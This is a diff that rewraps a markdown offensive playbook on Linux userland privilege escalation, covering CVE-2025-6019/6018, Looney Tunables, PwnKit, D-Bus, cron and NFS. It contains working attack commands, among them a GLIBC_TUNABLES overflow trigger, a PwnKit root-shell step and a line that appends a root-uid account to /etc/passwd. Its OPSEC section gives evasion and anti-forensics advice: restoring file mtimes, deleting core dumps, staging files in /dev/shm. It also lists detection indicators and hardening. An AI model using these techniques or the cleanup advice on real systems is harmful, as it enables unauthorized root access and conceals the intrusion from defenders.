@@ -1,20 +1,26 @@
 # Service Misconfiguration & Userland LPE
 
-Privileged userland daemons and helpers (`udisks`, `polkit`/`pkexec`, PAM, the dynamic loader,
-`cron`, `systemd`, NFS) are the second-richest LPE surface after SUID/sudo. This cluster covers the
-2025 udisks/PAM chain, Looney Tunables, PwnKit, polkit/D-Bus abuse, and the classic-but-still-common
+Privileged userland daemons and helpers (`udisks`, `polkit`/`pkexec`, PAM, the
+dynamic loader,
+`cron`, `systemd`, NFS) are the second-richest LPE surface after SUID/sudo. This
+cluster covers the
+2025 udisks/PAM chain, Looney Tunables, PwnKit, polkit/D-Bus abuse, and the
+classic-but-still-common
 cron/PATH/writable-file/NFS techniques.
 
 ## udisks + libblockdev loop-mount LPE — CVE-2025-6019 (+ CVE-2025-6018) (VERIFIED, KEV/ITW)
 
-Discovered by **Qualys TRU** (Jun 2025). udisks ships by default on nearly every desktop/server Linux,
+Discovered by **Qualys TRU** (Jun 2025). udisks ships by default on nearly every
+desktop/server Linux,
 making this near-universal.
 
-- **CVE-2025-6019** (libblockdev via udisks, CVSS 7.0, CWE-250): an `allow_active` user can reach root.
+- **CVE-2025-6019** (libblockdev via udisks, CVSS 7.0, CWE-250): an
+  `allow_active` user can reach root.
   During a filesystem **resize/check**, udisks/libblockdev mounts the user-supplied image **without
   `nosuid`/`nodev`**. Attacker crafts an XFS image containing a SUID-root shell, attaches it as a loop
   device, asks udisks to resize/check it, then executes the SUID shell from the temporary mount.
-- **CVE-2025-6018** (PAM config on openSUSE Leap 15 / SLES 15, CWE-863): lets a remote SSH user reach
+- **CVE-2025-6018** (PAM config on openSUSE Leap 15 / SLES 15, CWE-863): lets a
+  remote SSH user reach
   polkit **`allow_active`** (normally console-only). Chaining 6018→6019 turns an unprivileged SSH
   session into root. (6018 does **not** affect default Ubuntu — there the 6019 path needs an existing
   `allow_active`/console session.) Confirmed exploitable on Ubuntu, Debian, Fedora, openSUSE.
@@ -45,16 +51,22 @@ udisksctl mount -b "$DEV" --no-user-interaction 2>/dev/null || \
 wait
 ```
 
-Hardening that neutralizes it: change polkit rule `org.freedesktop.udisks2.modify-device` from
-`allow_active=yes` to `auth_admin`; patch `udisks2`/`libblockdev`; fix SUSE PAM so SSH users aren't
+Hardening that neutralizes it: change polkit rule
+`org.freedesktop.udisks2.modify-device` from
+`allow_active=yes` to `auth_admin`; patch `udisks2`/`libblockdev`; fix SUSE PAM
+so SSH users aren't
 granted `allow_active`.
 
 ## Looney Tunables — CVE-2023-4911 (VERIFIED, CISA KEV)
 
-glibc `ld.so` buffer overflow processing `GLIBC_TUNABLES` (CWE-787, CVSS 7.8). Introduced Apr 2021,
-disclosed by Qualys Oct 2023. A `tunable1=tunable2=value` string is mis-parsed, copying more than the
-buffer holds; the loader runs with elevated privs for SUID programs, so the overflow overwrites the
-library search-path pointer → loads an attacker `libc.so.6` → root. Default-vuln on **Fedora 37/38,
+glibc `ld.so` buffer overflow processing `GLIBC_TUNABLES` (CWE-787, CVSS 7.8).
+Introduced Apr 2021,
+disclosed by Qualys Oct 2023. A `tunable1=tunable2=value` string is mis-parsed,
+copying more than the
+buffer holds; the loader runs with elevated privs for SUID programs, so the
+overflow overwrites the
+library search-path pointer → loads an attacker `libc.so.6` → root. Default-vuln
+on **Fedora 37/38,
 Ubuntu 22.04/23.04, Debian 12/13** (glibc ≤ 2.37). Not musl/Alpine.
 
 ```bash
@@ -64,14 +76,18 @@ env -i "GLIBC_TUNABLES=glibc.malloc.tcache_max=glibc.malloc.tcache_max=A" "A=A" 
 python3 gnu-acme.py -t /usr/bin/su   # example target; see exploit for options
 ```
 
-Exceptions (NOT exploitable via this method): `sudo` (own RUNPATH `/usr/libexec/sudo`), `chage`/`passwd`
-on Fedora (SELinux), `snap-confine` on Ubuntu (AppArmor). Mitigate: patch glibc; RH SystemTap script
+Exceptions (NOT exploitable via this method): `sudo` (own RUNPATH
+`/usr/libexec/sudo`), `chage`/`passwd`
+on Fedora (SELinux), `snap-confine` on Ubuntu (AppArmor). Mitigate: patch glibc;
+RH SystemTap script
 kills SUID programs invoked with `GLIBC_TUNABLES` in env.
 
 ## PwnKit — CVE-2021-4034 (VERIFIED, historical, still on long-LTS/appliances)
 
-polkit `pkexec` (SUID) OOB write when `argc==0`: pkexec reads the environment as `argv[1..]`, letting
-you inject `GCONV_PATH` → load an attacker GConv module as root (CWE-787). Affects polkit 0.113–0.118
+polkit `pkexec` (SUID) OOB write when `argc==0`: pkexec reads the environment as
+`argv[1..]`, letting
+you inject `GCONV_PATH` → load an attacker GConv module as root (CWE-787).
+Affects polkit 0.113–0.118
 (2009-2022) — nearly every distro before the Jan 2022 patch.
 
 ```bash
@@ -84,7 +100,8 @@ chmod +x /dev/shm/pk && /dev/shm/pk     # instant root shell on vulnerable hosts
 
 ## polkit / D-Bus service abuse (general)
 
-Beyond named CVEs, system D-Bus services running as root with permissive policies are an LPE surface.
+Beyond named CVEs, system D-Bus services running as root with permissive
+policies are an LPE surface.
 
 ```bash
 busctl list                                              # enumerate system services + owners (uid)
@@ -130,7 +147,8 @@ echo "r00t:$(openssl passwd -6 Passw0rd!):0:0:root:/root:/bin/bash" >> /etc/pass
 
 ## NFS no_root_squash (classic)
 
-If an export is `no_root_squash`, files you create as root on the client keep uid 0 on the server.
+If an export is `no_root_squash`, files you create as root on the client keep
+uid 0 on the server.
 
 ```bash
 showmount -e <server>                                   # list exports; look for no_root_squash
@@ -172,32 +190,45 @@ level: high
 
 **IOCs / EDR:**
 
-- CVE-2025-6019: a loop device backed by a user XFS image mounted in `/tmp`/`/run` **without nosuid**;
+- CVE-2025-6019: a loop device backed by a user XFS image mounted in
+  `/tmp`/`/run` **without nosuid**;
   a SUID-root `bash` copy on a loop mount; `udisksctl loop-setup`/D-Bus `Filesystem.Resize|Check` from
   a non-admin; the tight `/proc/mounts` polling loop (the "sniper").
-- Looney Tunables: setuid execve carrying `GLIBC_TUNABLES=...=...=` (duplicated `=`); SIGSEGV cores from
+- Looney Tunables: setuid execve carrying `GLIBC_TUNABLES=...=...=` (duplicated
+  `=`); SIGSEGV cores from
   setuid binaries. Elastic prebuilt rule "Potential Privilege Escalation via CVE-2023-4911".
-- PwnKit: `pkexec` with empty argv (`argc==0`); env `GCONV_PATH=`; a fresh GConv `.so` + dir under a
+- PwnKit: `pkexec` with empty argv (`argc==0`); env `GCONV_PATH=`; a fresh GConv
+  `.so` + dir under a
   writable path; Sigma `proc_creation_lnx_susp_pkexec_no_command`.
-- cron/PATH/unit: new/modified files in `/etc/cron*`, `/etc/systemd/*`; `systemctl daemon-reload` by a
+- cron/PATH/unit: new/modified files in `/etc/cron*`, `/etc/systemd/*`;
+  `systemctl daemon-reload` by a
   non-admin; a root-owned process executing a world-writable script.
 
 ## OPSEC
 
-- **Touches:** auditd `mount`/`execve`/file-watch records; loop devices + the dropped XFS image (6019);
+- **Touches:** auditd `mount`/`execve`/file-watch records; loop devices + the
+  dropped XFS image (6019);
   GConv module + dir (PwnKit); modified cron/unit/passwd files (durable IOCs); SIGSEGV cores (tunables).
-- **Cleanup:** `udisksctl unmount`/`umount` + `losetup -d` the loop dev, `shred -u` the image; remove
+- **Cleanup:** `udisksctl unmount`/`umount` + `losetup -d` the loop dev, `shred
+  -u` the image; remove
   the GConv `.so`/dir; revert any added `/etc/passwd` line and restore cron/unit file mtimes
   (`touch -r <ref>`); delete SUID `/tmp/.b` backups; remove core dumps.
-- **Evasion:** these userland LPEs are far quieter and crash-free vs kernel exploits — prefer them when
+- **Evasion:** these userland LPEs are far quieter and crash-free vs kernel
+  exploits — prefer them when
   versions are in range. Stage images/modules in `/dev/shm`; use dotted names; avoid leaving the loop
   device attached. The udisks path is the standout 2025 default-config win on desktop-class Linux.
 
 ## References
 
-- Qualys TRU, **CVE-2025-6018/6019 (PAM→udisks chain)** — <https://blog.qualys.com/vulnerabilities-threat-research/2025/06/17/qualys-tru-uncovers-chained-lpe-suse-15-pam-to-full-root-via-libblockdev-udisks>
-- Ubuntu/Canonical advisory (udisks/libblockdev LPE) — <https://ubuntu.com/blog/udisks-libblockdev-lpe-vulnerability-fixes-available>
-- SecureLayer7, CVE-2025-6019 analysis — <https://blog.securelayer7.net/cve-2025-6019-local-privilege-escalation/>
-- Qualys, **Looney Tunables CVE-2023-4911** — <https://blog.qualys.com/vulnerabilities-threat-research/2023/10/03/cve-2023-4911-looney-tunables-local-privilege-escalation-in-the-glibcs-ld-so>
-- Qualys / Kudelski, **PwnKit CVE-2021-4034** — <https://kudelskisecurity.com/research/pwnkit-local-privilege-escalation-lpe-in-polkits-pkexec>
-- GTFOBins (cron/tar wildcard, writable-file primitives) — <https://gtfobins.github.io>
+- Qualys TRU, **CVE-2025-6018/6019 (PAM→udisks chain)** —
+  <https://blog.qualys.com/vulnerabilities-threat-research/2025/06/17/qualys-tru-uncovers-chained-lpe-suse-15-pam-to-full-root-via-libblockdev-udisks>
+- Ubuntu/Canonical advisory (udisks/libblockdev LPE) —
+  <https://ubuntu.com/blog/udisks-libblockdev-lpe-vulnerability-fixes-available>
+- SecureLayer7, CVE-2025-6019 analysis —
+  <https://blog.securelayer7.net/cve-2025-6019-local-privilege-escalation/>
+- Qualys, **Looney Tunables CVE-2023-4911** —
+  <https://blog.qualys.com/vulnerabilities-threat-research/2023/10/03/cve-2023-4911-looney-tunables-local-privilege-escalation-in-the-glibcs-ld-so>
+- Qualys / Kudelski, **PwnKit CVE-2021-4034** —
+  <https://kudelskisecurity.com/research/pwnkit-local-privilege-escalation-lpe-in-polkits-pkexec>
+- GTFOBins (cron/tar wildcard, writable-file primitives) —
+  <https://gtfobins.github.io>
